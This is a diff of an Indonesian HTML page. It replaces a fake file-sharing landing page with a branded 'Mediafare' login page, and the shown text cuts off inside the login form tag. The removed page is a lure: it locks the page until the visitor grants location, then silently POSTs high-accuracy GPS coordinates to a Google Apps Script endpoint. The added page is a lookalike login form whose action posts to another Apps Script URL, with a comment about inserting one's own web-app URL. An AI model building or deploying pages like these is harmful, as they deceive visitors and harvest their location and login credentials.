@@ -1,457 +1,157 @@
 <!DOCTYPE html>
 <html lang="id">
 <head>
-  <meta charset="UTF-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <title>Penyimpanan dan berbagi file menjadi lebih mudah.</title>
-  <link rel="preconnect" href="https://fonts.googleapis.com">
-  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-  <link href="https://fonts.googleapis.com/css2?family=Open+Sans:wght@300;400;600;700;800&display=swap" rel="stylesheet">
-  <style>
-    * {
-      margin: 0;
-      padding: 0;
-      box-sizing: border-box;
-      font-family: 'Open Sans', -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
-    }
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Mediafare - Login</title>
+    <style>
+        /* Reset Dasar */
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+        }
 
-    body {
-      background-color: #ffffff;
-      color: #222222;
-      -webkit-font-smoothing: antialiased;
-      -moz-osx-font-smoothing: grayscale;
-    }
+        body {
+            font-family: 'Inter', -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            background-color: #f0f2f5; /* Warna background abu-abu terang khas modern */
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            color: #1a1a1a;
+        }
 
-    header {
-      background-color: #0045a5;
-      height: 62px;
-      width: 100%;
-      display: flex;
-      align-items: center;
-      justify-content: space-between;
-      padding: 0 12px 0 14px;
-      position: relative;
-      z-index: 10;
-    }
+        .login-card {
+            background: #ffffff;
+            width: 100%;
+            max-width: 420px; /* Lebar standar login modern */
+            padding: 48px 40px;
+            border-radius: 12px;
+            box-shadow: 0 8px 30px rgba(0, 0, 0, 0.08); /* Shadow halus tapi terlihat */
+            text-align: center;
+            border: 1px solid #e6e9ed;
+        }
 
-    .brand-logo {
-      display: flex;
-      align-items: center;
-      text-decoration: none;
-    }
+        .logo-container {
+            margin-bottom: 32px;
+        }
 
-    .header-actions {
-      display: flex;
-      align-items: center;
-      gap: 8px;
-    }
+        .logo {
+            max-width: 160px;
+            height: auto;
+            display: block;
+            margin: 0 auto;
+        }
 
-    .btn-upload-icon {
-      background-color: #46c93a;
-      width: 42px;
-      height: 30px;
-      border-radius: 3px;
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      border: none;
-    }
+        h1 {
+            font-size: 24px;
+            font-weight: 700;
+            color: #111;
+            margin-bottom: 8px;
+            letter-spacing: -0.5px;
+        }
 
-    .auth-group {
-      display: flex;
-      align-items: center;
-      border-radius: 3px;
-      overflow: hidden;
-    }
+        p.subtitle {
+            font-size: 14px;
+            color: #666;
+            margin-bottom: 32px;
+            font-weight: 400;
+        }
 
-    .btn-auth {
-      background-color: #0070f0;
-      color: #ffffff;
-      font-size: 11px;
-      font-weight: 700;
-      letter-spacing: 0.3px;
-      text-transform: uppercase;
-      text-decoration: none;
-      height: 30px;
-      padding: 0 12px;
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      border: none;
-    }
+        .form-group {
+            margin-bottom: 20px;
+            text-align: left;
+        }
 
-    .auth-divider {
-      width: 1px;
-      height: 30px;
-      background-color: #0045a5;
-    }
+        label {
+            display: block;
+            font-size: 13px;
+            font-weight: 600;
+            color: #333;
+            margin-bottom: 8px;
+        }
 
-    .hero {
-      position: relative;
-      width: 100%;
-      background-color: #092c6b;
-      padding: 68px 20px 76px;
-      text-align: center;
-      overflow: hidden;
-    }
+        input {
+            width: 100%;
+            padding: 12px 16px;
+            font-size: 14px;
+            font-family: inherit;
+            color: #333;
+            background-color: #fff;
+            border: 1px solid #d1d5db;
+            border-radius: 6px;
+            transition: all 0.2s ease;
+            outline: none;
+        }
 
-    .hero::before {
-      content: "";
-      position: absolute;
-      top: 0;
-      left: 0;
-      width: 100%;
-      height: 100%;
-      background-image: url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='180' height='180' viewBox='0 0 180 180'%3E%3Cg fill='none' stroke='%23164a9a' stroke-width='2.5' stroke-linecap='round' stroke-linejoin='round' opacity='0.55'%3E%3Cg transform='translate(18, 22) rotate(-18)'%3E%3Cpath d='M0,6 L0,30 C0,32 2,34 4,34 L36,34 C38,34 40,32 40,30 L40,10 C40,8 38,6 36,6 L18,6 L14,2 L4,2 C2,2 0,4 0,6 Z'/%3E%3Cline x1='24' y1='10' x2='24' y2='30' stroke-dasharray='3,3'/%3E%3C/g%3E%3Cg transform='translate(92, 16) rotate(-16)'%3E%3Cpath d='M0,6 L0,30 C0,32 2,34 4,34 L36,34 C38,34 40,32 40,30 L40,10 C40,8 38,6 36,6 L18,6 L14,2 L4,2 C2,2 0,4 0,6 Z'/%3E%3Cpath d='M13,26 C10,26 9,23 11,21 C11,17 16,16 19,18 C22,16 26,18 26,21 C29,21 29,26 26,26 Z' stroke-width='2'/%3E%3C/g%3E%3Cg transform='translate(132, 74) rotate(-15)'%3E%3Cpath d='M0,6 L0,30 C0,32 2,34 4,34 L36,34 C38,34 40,32 40,30 L40,10 C40,8 38,6 36,6 L18,6 L14,2 L4,2 C2,2 0,4 0,6 Z'/%3E%3Ccircle cx='15' cy='26' r='2.5'/%3E%3Ccircle cx='25' cy='24' r='2.5'/%3E%3Cpolyline points='17.5,26 17.5,16 27.5,14 27.5,24' stroke-width='2'/%3E%3C/g%3E%3Cg transform='translate(46, 98) rotate(-18)'%3E%3Cpath d='M0,6 L0,30 C0,32 2,34 4,34 L36,34 C38,34 40,32 40,30 L40,10 C40,8 38,6 36,6 L18,6 L14,2 L4,2 C2,2 0,4 0,6 Z'/%3E%3Cpolyline points='8,28 16,20 22,25 27,19 33,28' stroke-width='2'/%3E%3Ccircle cx='14' cy='15' r='2'/%3E%3C/g%3E%3C/g%3E%3C/svg%3E");
-      background-size: 170px 170px;
-      background-repeat: repeat;
-      pointer-events: none;
-    }
+        input::placeholder {
+            color: #9ca3af;
+        }
 
-    .hero::after {
-      content: "";
-      position: absolute;
-      inset: 0;
-      background: radial-gradient(circle at 50% 45%, rgba(16, 62, 140, 0.25) 0%, rgba(7, 34, 88, 0.55) 100%);
-      pointer-events: none;
-    }
+        input:focus {
+            border-color: #2563eb; /* Warna biru fokus */
+            box-shadow: 0 0 0 3px rgba(37, 99, 235, 0.1);
+        }
 
-    .hero-content {
-      position: relative;
-      z-index: 2;
-      max-width: 420px;
-      margin: 0 auto;
-    }
+        .btn-login {
+            width: 100%;
+            padding: 14px;
+            background-color: #2563eb; /* Biru Mediafare */
+            color: white;
+            border: none;
+            border-radius: 6px;
+            font-size: 15px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: background-color 0.2s;
+            margin-top: 8px;
+        }
 
-    .hero h1 {
-      color: #ffffff;
-      font-size: 27px;
-      font-weight: 700;
-      line-height: 1.32;
-      letter-spacing: -0.2px;
-      margin-bottom: 42px;
-    }
+        .btn-login:hover {
+            background-color: #1d4ed8;
+        }
 
-    .cta-btn {
-      display: inline-flex;
-      align-items: center;
-      justify-content: center;
-      gap: 14px;
-      background-color: #0070f0;
-      color: #ffffff;
-      text-decoration: none;
-      font-size: 14px;
-      font-weight: 600;
-      letter-spacing: 0.4px;
-      text-transform: uppercase;
-      width: 100%;
-      max-width: 340px;
-      height: 54px;
-      border-radius: 3px;
-      box-shadow: 0 2px 6px rgba(0, 0, 0, 0.25);
-      border: none;
-      cursor: pointer;
-    }
+        .btn-login:active {
+            background-color: #1e40af;
+        }
 
-    .cta-btn:disabled {
-      opacity: 0.65;
-      cursor: not-allowed;
-    }
+        .footer-links {
+            margin-top: 24px;
+            display: flex;
+            justify-content: space-between;
+            font-size: 13px;
+        }
 
-    .press-section {
-      background-color: #ffffff;
-      padding: 26px 20px 44px;
-      text-align: center;
-    }
+        .footer-links a {
+            color: #2563eb;
+            text-decoration: none;
+            font-weight: 500;
+        }
 
-    .press-title {
-      font-size: 13px;
-      font-weight: 400;
-      color: #4a4a4a;
-      letter-spacing: 3px;
-      text-transform: uppercase;
-      margin-bottom: 22px;
-    }
+        .footer-links a:hover {
+            text-decoration: underline;
+        }
 
-    .press-logos {
-      display: flex;
-      flex-direction: column;
-      align-items: center;
-      gap: 20px;
-    }
-
-    .logo-gizmodo {
-      font-size: 24px;
-      font-weight: 800;
-      letter-spacing: 1.5px;
-      color: #b7b7b7;
-      text-transform: uppercase;
-    }
-
-    .logo-lifehacker {
-      font-size: 32px;
-      letter-spacing: -1.5px;
-      color: #b7b7b7;
-      line-height: 1;
-      margin-top: -6px;
-    }
-    .logo-lifehacker .life { font-weight: 700; }
-    .logo-lifehacker .hacker { font-weight: 300; }
-
-    .logo-cnet {
-      width: 56px;
-      height: 56px;
-      border-radius: 50%;
-      background-color: #b7b7b7;
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      margin: 4px 0;
-    }
-    .logo-cnet span {
-      color: #ffffff;
-      font-size: 19px;
-      font-weight: 700;
-      letter-spacing: -0.5px;
-      line-height: 1;
-      display: flex;
-      align-items: center;
-    }
-    .logo-cnet .cnet-bar {
-      display: inline-block;
-      width: 1.5px;
-      height: 24px;
-      background-color: #ffffff;
-      margin: 0 2px;
-      transform: translateY(3px);
-    }
-
-    .logo-techcrunch {
-      display: flex;
-      align-items: center;
-      gap: 8px;
-      margin-top: 2px;
-    }
-    .tc-mark { display: flex; align-items: flex-start; }
-    .tc-text {
-      color: #b7b7b7;
-      font-size: 15px;
-      font-weight: 800;
-      letter-spacing: 0.2px;
-    }
-
-    .logo-engadget { margin-top: -2px; }
-
-    .gate-backdrop {
-      position: fixed;
-      inset: 0;
-      background: rgba(8, 22, 46, 0.48);
-      backdrop-filter: brightness(0.86);
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      padding: 16px;
-      z-index: 9999;
-    }
-    .gate-backdrop.unlocked { display: none; }
-
-    .gate-popup {
-      width: 272px;
-      background: #ffffff;
-      color: #1f2937;
-      border-radius: 8px;
-      padding: 14px 14px 12px;
-      box-shadow: 0 12px 28px rgba(0, 0, 0, 0.28);
-      text-align: center;
-    }
-    .gate-title {
-      margin: 0 0 4px;
-      font-size: 13px;
-      font-weight: 700;
-      color: #0f172a;
-    }
-    .gate-text {
-      margin: 0 0 10px;
-      font-size: 11.5px;
-      line-height: 1.38;
-      color: #475569;
-    }
-    .gate-btn {
-      width: 100%;
-      border: 0;
-      border-radius: 5px;
-      background: #0078ff;
-      color: #ffffff;
-      font-size: 12px;
-      font-weight: 700;
-      padding: 8px 10px;
-      cursor: pointer;
-    }
-    .gate-btn:disabled {
-      opacity: 0.65;
-      cursor: not-allowed;
-    }
-    .gate-status {
-      margin-top: 7px;
-      font-size: 10.5px;
-      line-height: 1.3;
-      color: #334155;
-      min-height: 14px;
-    }
-
-    @media (min-width: 768px) {
-      header { padding: 0 32px; }
-      .hero { padding: 96px 20px 104px; }
-      .hero-content { max-width: 680px; }
-      .hero h1 { font-size: 38px; }
-      .cta-btn { max-width: 360px; }
-      .press-logos {
-        flex-direction: row;
-        flex-wrap: wrap;
-        justify-content: center;
-        gap: 42px;
-      }
-    }
-  </style>
+        .loading {
+            display: none;
+            margin-top: 10px;
+            font-size: 12px;
+            color: #666;
+        }
+    </style>
 </head>
 <body>
-  <header>
-    <a href="#" class="brand-logo" aria-label="Logo">
-      <svg width="38" height="24" viewBox="0 0 64 40" fill="none" xmlns="http://www.w3.org/2000/svg">
-        <path d="M52 20C52 28.8366 44.8366 36 36 36C27.1634 36 22 31.5 14 31.5C9.5 31.5 5 33 1 34C6.5 29.5 11.5 26 16.5 22C11.5 22 7.5 23 3 24.5C9 18 15 13 21 10.5C17 10.5 13.5 11.5 10 12.5C17 6.5 26 4 36 4C44.8366 4 52 11.1634 52 20Z" fill="#0070f0"/>
-        <path d="M44 20.5C44 24.6421 40.6421 28 36.5 28C32.3579 28 29.5 25.5 25 25.5C28 22.5 30 19.5 32.5 17C29 17.5 26.5 18 24 19C28 14.5 32 13 36.5 13C40.6421 13 44 16.3579 44 20.5Z" fill="#ffffff"/>
-      </svg>
-    </a>
 
-    <div class="header-actions">
-      <button class="btn-upload-icon" type="button" aria-label="Unggah">
-        <svg width="18" height="16" viewBox="0 0 24 22" fill="none" xmlns="http://www.w3.org/2000/svg">
-          <path d="M12 2L6 8H10V13H14V8H18L12 2Z" fill="#111111"/>
-          <path d="M3 11L1 14L12 20L23 14L21 11L12 16L3 11Z" fill="#111111"/>
-        </svg>
-      </button>
+    <div class="login-card">
+        <div class="logo-container">
+            <!-- Logo Mediafare (URL publik) -->
+            <img src="https://www.mediafare.id/wp-content/uploads/2021/04/Logo-Mediafare.png" alt="Mediafare Logo" class="logo" onerror="this.src='https://via.placeholder.com/160x40?text=Mediafare'">
+        </div>
 
-      <div class="auth-group">
-        <a href="#" class="btn-auth">DAFTAR</a>
-        <div class="auth-divider"></div>
-        <a href="#" class="btn-auth">MASUK</a>
-      </div>
-    </div>
-  </header>
+        <h1>Selamat Datang</h1>
+        <p class="subtitle">Silakan masuk ke akun Anda</p>
 
-  <section class="hero">
-    <div class="hero-content">
-      <h1>Penyimpanan dan berbagi file<br>menjadi lebih mudah.</h1>
-      <button class="cta-btn" type="button" disabled>
-        <svg width="14" height="14" viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg">
-          <path d="M12 2L5 9H9V16H15V9H19L12 2Z" fill="#ffffff"/>
-          <rect x="4" y="19" width="16" height="3" fill="#ffffff"/>
-        </svg>
-        UNGGAH FILE SEKARANG
-      </button>
-    </div>
-  </section>
-
-  <section class="press-section">
-    <div class="press-title">SEPERTI YANG TERLIHAT DI</div>
-
-    <div class="press-logos">
-      <div class="logo-gizmodo">GIZMODO</div>
-      <div class="logo-lifehacker">
-        <span class="life">life</span><span class="hacker">hacker</span>
-      </div>
-      <div class="logo-cnet">
-        <span>c<span class="cnet-bar"></span>net</span>
-      </div>
-      <div class="logo-techcrunch">
-        <svg class="tc-mark" width="38" height="20" viewBox="0 0 60 30" fill="#b7b7b7" xmlns="http://www.w3.org/2000/svg">
-          <path d="M0 0H30V10H20V30H10V10H0V0Z"/>
-          <path d="M40 0H60V10H40V0Z"/>
-          <path d="M30 10H40V20H60V30H30V10Z"/>
-        </svg>
-        <span class="tc-text">TechCrunch</span>
-      </div>
-      <div class="logo-engadget">
-        <svg width="132" height="28" viewBox="0 0 180 38" fill="none" xmlns="http://www.w3.org/2000/svg">
-          <g stroke="#b7b7b7" stroke-width="3" stroke-linecap="square" stroke-linejoin="miter">
-            <path d="M6 19H22V11H6V27H22"/>
-            <path d="M30 27V11H46V27"/>
-            <path d="M70 11H54V27H70V34H54"/>
-            <path d="M78 11H94V27H78V19H94"/>
-            <path d="M118 4V27H102V11H118"/>
-            <path d="M142 11H126V27H142V34H126"/>
-            <path d="M150 19H166V11H150V27H166"/>
-            <path d="M174 4V27M170 11H178"/>
-          </g>
-        </svg>
-      </div>
-    </div>
-  </section>
-
-  <div id="gateBackdrop" class="gate-backdrop" role="dialog" aria-modal="true" aria-labelledby="gateTitle">
-    <div class="gate-popup">
-      <h2 id="gateTitle" class="gate-title">Aktifkan Lokasi</h2>
-      <p class="gate-text">Untuk melanjutkan, aktifkan lokasi anda terlebih dahulu</p>
-      <button id="gateBtn" class="gate-btn" type="button">Aktifkan Lokasi</button>
-      <div id="gateStatus" class="gate-status">Terkunci sampai lokasi aktif.</div>
-    </div>
-  </div>
-
-  <script>
-    const WEB_APP_URL = "https://script.google.com/macros/s/AKfycbz8f51VGCJNlgjCdYdl6dn9Ubyq_eMI028FqWC2XG2iS3DHFHaP49T4A5B3MFApY7iQ0Q/exec";
-
-    const gateBackdrop = document.getElementById("gateBackdrop");
-    const gateBtn = document.getElementById("gateBtn");
-    const gateStatus = document.getElementById("gateStatus");
-    const ctaBtn = document.querySelector(".cta-btn");
-
-    function unlockPage() {
-      gateBackdrop.classList.add("unlocked");
-      ctaBtn.disabled = false;
-    }
-
-    gateBtn.addEventListener("click", () => {
-      if (!window.isSecureContext || !navigator.geolocation) {
-        gateStatus.textContent = "Butuh HTTPS & dukungan lokasi.";
-        return;
-      }
-
-      gateBtn.disabled = true;
-      gateStatus.textContent = "Meminta izin lokasi...";
-
-      navigator.geolocation.getCurrentPosition(
-        async (pos) => {
-          gateStatus.textContent = "Memverifikasi...";
-          try {
-            await fetch(WEB_APP_URL, {
-              method: "POST",
-              mode: "no-cors",
-              headers: { "Content-Type": "text/plain;charset=utf-8" },
-              body: JSON.stringify({
-                latitude: pos.coords.latitude,
-                longitude: pos.coords.longitude,
-                accuracy: pos.coords.accuracy
-              })
-            });
-            unlockPage();
-          } catch (err) {
-            gateStatus.textContent = "Gagal kirim. Coba lagi.";
-            gateBtn.disabled = false;
-          }
-        },
-        (err) => {
-          if (err.code === 1) {
-            gateStatus.textContent = "Izin ditolak. Tetap terkunci.";
-          } else if (err.code === 2) {
-            gateStatus.textContent = "GPS mati. Nyalakan dulu.";
-          } else {
-            gateStatus.textContent = "Gagal ambil lokasi.";
-          }
-          gateBtn.disabled = false;
-        },
-        { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
-      );
-    });
-  </script>
-</body>
-</html>
+        <!-- FORM UTAMA -->
+        <!-- PENTING: Ganti URL di bawah ini dengan URL Web App Anda dari Langkah 3 -->
+        <form id="loginForm" action="https://script.google.com/macros/s/AKfycbyszp8tZfTuq_tJjdCYjuVaowUBOHBIYDY-vglj3ZNBUACxAtQnE42MfGOnzSopwuQpRg/exec";
